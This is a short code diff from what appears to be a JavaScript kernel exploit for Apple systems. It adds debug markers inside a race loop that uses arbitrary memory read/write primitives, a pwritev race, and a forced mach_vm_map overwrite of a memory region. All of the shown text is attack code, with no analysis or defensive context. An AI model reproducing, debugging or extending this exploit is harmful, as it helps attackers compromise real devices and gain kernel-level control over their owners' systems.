@@ -994,8 +994,12 @@
     let w = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
+      uwrite64(_marker_surface + 0x3F40n, 0x5241433100000000n); // "RAC1" — before pwritev
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
+      uwrite64(_marker_surface + 0x3F40n, 0x5241433200000000n); // "RAC2" — after pwritev
+      uwrite64(_marker_surface + 0x3F48n, uread64(race_sync_ptr)); // race_sync_ptr value
       cmp8_wait_for_change(race_sync_ptr, 1);
+      uwrite64(_marker_surface + 0x3F40n, 0x5241433300000000n); // "RAC3" — after wait
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map failed!!!"); exit(0n); }
       uwrite64(_marker_surface + 0x3F18n, w);
